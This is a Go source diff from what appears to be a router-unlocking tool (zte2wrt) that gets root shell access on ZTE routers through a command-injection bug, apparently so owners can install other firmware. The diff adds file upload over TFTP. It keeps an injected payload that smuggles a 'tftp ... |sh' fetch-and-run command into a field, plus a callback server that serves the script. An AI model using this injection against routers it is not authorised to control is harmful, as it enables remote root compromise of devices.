@@ -495,7 +495,7 @@ func (c *Client) Run(ctx context.Context, command string) (*transport.ShellResul
 	c.mu.Lock()
 	defer c.mu.Unlock()
 	var out bytes.Buffer
-	res, err := c.runCommand(ctx, command, &out, true)
+	res, err := c.runCommand(ctx, command, nil, &out, true)
 	if res != nil {
 		res.Stdout = out.String()
 	}
@@ -507,14 +507,14 @@ func (c *Client) Run(ctx context.Context, command string) (*transport.ShellResul
 func (c *Client) Stream(ctx context.Context, command string, dst io.Writer) (*transport.ShellResult, error) {
 	c.mu.Lock()
 	defer c.mu.Unlock()
-	return c.runCommand(ctx, command, dst, false)
+	return c.runCommand(ctx, command, nil, dst, false)
 }
 
 // StreamCombined executes one command as root and streams combined stdout/stderr to dst.
 func (c *Client) StreamCombined(ctx context.Context, command string, dst io.Writer) (*transport.ShellResult, error) {
 	c.mu.Lock()
 	defer c.mu.Unlock()
-	return c.runCommand(ctx, command, dst, true)
+	return c.runCommand(ctx, command, nil, dst, true)
 }
 
 type commandResult struct {
@@ -529,6 +529,7 @@ type callbackServer struct {
 	routerIP   net.IP
 	token      string
 	script     []byte
+	file       []byte // also offered for download, TFTP only
 	dst        io.Writer
 	md5        hash.Hash
 	sha256     hash.Hash
@@ -541,7 +542,7 @@ type callbackServer struct {
 	marker     *regexp.Regexp
 }
 
-func newCallbackServer(cfg Config, command, token string, dst io.Writer, combineStderr, useTFTP bool) (*callbackServer, error) {
+func newCallbackServer(cfg Config, command, token string, file []byte, dst io.Writer, combineStderr, useTFTP bool) (*callbackServer, error) {
 	localIP := cfg.LocalIP
 	if localIP == "" {
 		var err error
@@ -560,6 +561,7 @@ func newCallbackServer(cfg Config, command, token string, dst io.Writer, combine
 	c := &callbackServer{
 		routerIP: routerIP,
 		token:    token,
+		file:     file,
 		dst:      dst,
 		md5:      md5.New(),
 		sha256:   sha256.New(),
@@ -585,6 +587,7 @@ func newCallbackServer(cfg Config, command, token string, dst io.Writer, combine
 		c.closer, c.addr = pc, pc.LocalAddr().String()+"/udp"
 		c.payload = "x;tftp -gl- -r" + tftpScriptName + " " + localIP + " " + port + "|sh;#"
 		setup, put = tftpPutScript(token, localIP, port)
+		setup += "ZTE2WRT_TFTP='" + localIP + " " + port + "'; export ZTE2WRT_TFTP\n"
 	} else {
 		c.addr = ln.Addr().String()
 		// This is the exact live-verified DE B08 0xd1 injection primitive.
@@ -758,7 +761,7 @@ func noCallbackError(addr string, err error) error {
 	return fmt.Errorf("%w on %s (allow inbound connections in your firewall, e.g. Windows Firewall, ufw, or nftables, or check local IP): %w", ErrNoCallback, addr, err)
 }
 
-func (c *Client) runCommand(ctx context.Context, command string, dst io.Writer, combineStderr bool) (*transport.ShellResult, error) {
+func (c *Client) runCommand(ctx context.Context, command string, file []byte, dst io.Writer, combineStderr bool) (*transport.ShellResult, error) {
 	if strings.ContainsRune(command, 0) {
 		return nil, errors.New("router command contains NUL byte")
 	}
@@ -770,7 +773,7 @@ func (c *Client) runCommand(ctx context.Context, command string, dst io.Writer, 
 		ctx, cancel = context.WithTimeout(ctx, c.cfg.CommandTimeout)
 		defer cancel()
 	}
-	res, err := c.runCallback(ctx, command, dst, combineStderr)
+	res, err := c.runCallback(ctx, command, file, dst, combineStderr)
 	if errors.Is(err, errNoCurl) && !c.useTFTP {
 		ok, hasErr := c.has(ctx, "tftp")
 		if hasErr != nil {
@@ -780,20 +783,20 @@ func (c *Client) runCommand(ctx context.Context, command string, dst io.Writer, 
 			return nil, fmt.Errorf("%w: %w and no tftp either", ErrAccessDenied, err)
 		}
 		c.useTFTP = true
-		return c.runCallback(ctx, command, dst, combineStderr)
+		return c.runCallback(ctx, command, file, dst, combineStderr)
 	}
 	return res, err
 }
 
 // runCallback runs one command whose script and output travel over curl or
 // tftp. It returns errNoCurl if nothing ran because the router has no curl.
-func (c *Client) runCallback(ctx context.Context, command string, dst io.Writer, combineStderr bool) (*transport.ShellResult, error) {
+func (c *Client) runCallback(ctx context.Context, command string, file []byte, dst io.Writer, combineStderr bool) (*transport.ShellResult, error) {
 	start := time.Now()
 	token, err := transport.RandomHex(16)
 	if err != nil {
 		return nil, err
 	}
-	callback, err := newCallbackServer(c.cfg, command, token, dst, combineStderr, c.useTFTP)
+	callback, err := newCallbackServer(c.cfg, command, token, file, dst, combineStderr, c.useTFTP)
 	if err != nil {
 		return nil, err
 	}
@@ -855,7 +858,7 @@ func (c *Client) UploadBytes(ctx context.Context, data []byte, remotePath string
 	shaHex := hex.EncodeToString(s[:])
 	err := c.upload(ctx, remotePath, func(relay *transport.LANRelayServer) string {
 		return relay.RegisterBytes("upload.bin", "application/octet-stream", data)
-	})
+	}, func() ([]byte, error) { return data, nil })
 	return int64(len(data)), md5Hex, shaHex, err
 }
 
@@ -880,34 +883,46 @@ func (c *Client) UploadFile(ctx context.Context, localPath, remotePath string, o
 	}
 	err = c.upload(ctx, remotePath, func(relay *transport.LANRelayServer) string {
 		return relay.RegisterFile("upload.bin", "application/octet-stream", localPath)
-	})
+	}, func() ([]byte, error) { return os.ReadFile(localPath) })
 	if err == nil && onProgress != nil {
 		onProgress(total, total)
 	}
 	return total, hex.EncodeToString(m.Sum(nil)), hex.EncodeToString(s.Sum(nil)), err
 }
 
-func (c *Client) upload(ctx context.Context, remotePath string, register func(*transport.LANRelayServer) string) error {
+func (c *Client) upload(ctx context.Context, remotePath string, register func(*transport.LANRelayServer) string, read func() ([]byte, error)) error {
 	if remotePath == "" || strings.ContainsRune(remotePath, 0) {
 		return errors.New("invalid remote upload path")
 	}
 	c.mu.Lock()
 	defer c.mu.Unlock()
-	relay, err := transport.NewLANRelayServer(c.cfg.LocalIP, c.cfg.RouterIP)
-	if err != nil {
-		return err
-	}
-	defer relay.Close()
-	url := register(relay)
 	tmpPath := remotePath + ".zte2wrt-upload"
-	cmd := "curl -fsSL -o " + transport.ShellQuote(tmpPath) + " " + transport.ShellQuote(url) +
-		" && mv " + transport.ShellQuote(tmpPath) + " " + transport.ShellQuote(remotePath)
-	res, err := c.runCommand(ctx, cmd, io.Discard, true)
-	if err != nil {
-		return err
+	move := " && mv " + transport.ShellQuote(tmpPath) + " " + transport.ShellQuote(remotePath)
+	var res *transport.ShellResult
+	if !c.useTFTP {
+		relay, err := transport.NewLANRelayServer(c.cfg.LocalIP, c.cfg.RouterIP)
+		if err != nil {
+			return err
+		}
+		defer relay.Close()
+		cmd := "curl -fsSL -o " + transport.ShellQuote(tmpPath) + " " + transport.ShellQuote(register(relay)) + move
+		if res, err = c.runCommand(ctx, cmd, nil, io.Discard, true); err != nil {
+			return err
+		}
 	}
-	if res.ExitCode != 0 && c.useTFTP {
-		return fmt.Errorf("%w, which copying files to the router needs", errNoCurl)
+	// The command above also finds out that the router has no curl.
+	if c.useTFTP {
+		file, err := read()
+		if err != nil {
+			return err
+		}
+		if len(file) >= tftpBlockSize<<16 {
+			return fmt.Errorf("file of %d bytes is too large for TFTP", len(file))
+		}
+		cmd := "tftp -g -l " + transport.ShellQuote(tmpPath) + " -r " + tftpFileName + " $ZTE2WRT_TFTP" + move
+		if res, err = c.runCommand(ctx, cmd, file, io.Discard, true); err != nil {
+			return err
+		}
 	}
 	if res.ExitCode != 0 {
 		return fmt.Errorf("router upload exited with status %d", res.ExitCode)
